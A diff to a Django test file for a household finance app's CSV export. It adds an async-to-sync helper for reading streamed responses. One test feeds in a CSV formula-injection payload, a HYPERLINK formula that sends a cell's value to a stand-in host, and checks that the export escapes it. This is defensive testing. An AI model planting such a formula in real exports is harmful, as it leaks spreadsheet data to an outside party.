@@ -4,6 +4,7 @@ from datetime import date, timedelta
 from decimal import Decimal
 
 import pytest
+from asgiref.sync import async_to_sync
 from django.utils import timezone
 
 from conftest import CategoriaFactory, CuentaFactory, HogarFactory, MovimientoFactory
@@ -181,11 +182,21 @@ def test_recategorizar_en_bloque_solo_del_hogar(cliente, escenario):
     assert sorted(int(r.object_id) for r in auditados) == sorted(m.pk for m in mios)
 
 
+def leer(respuesta) -> bytes:
+    """El CSV es un generador ASÍNCRONO (va en streaming con ASGI): el cliente de test es síncrono, así que se recorre
+    en un bucle de eventos aparte. thread_sensitive=True lo devuelve a este hilo: la misma conexión y transacción."""
+
+    async def todo():
+        return b"".join([trozo async for trozo in respuesta.streaming_content])
+
+    return async_to_sync(todo)()
+
+
 def test_exportar_csv(cliente, escenario):
     hogar, roles, cuenta, comida, _ = escenario
     MovimientoFactory(cuenta=cuenta, concepto="Pan", importe=Decimal("-1.20"), categoria=comida, etiquetas=["casa"])
     r = cliente(roles["lector"]).get(f"{url(hogar)}exportar/")
-    contenido = b"".join(r.streaming_content).decode()
+    contenido = leer(r).decode()
     assert r["Content-Type"].startswith("text/csv")
     assert "Pan;-1,20;Común;Comida;casa" in contenido
 
@@ -196,7 +207,7 @@ def test_exportar_csv_sin_formulas(cliente, escenario):
     concepto = '=HYPERLINK("https://ejemplo.test/?d="&A2;"Ver")'
     MovimientoFactory(cuenta=cuenta, concepto=concepto, importe=Decimal("-12.50"), etiquetas=["@casa", "viaje"])
     r = cliente(roles["lector"]).get(f"{url(hogar)}exportar/")
-    filas = list(csv.reader(io.StringIO(b"".join(r.streaming_content).decode()), delimiter=";"))
+    filas = list(csv.reader(io.StringIO(leer(r).decode()), delimiter=";"))
     assert filas[1][1:] == ["'" + concepto, "-12,50", "Común", "", "'@casa,viaje"]  # el importe, sin apóstrofo
 
 
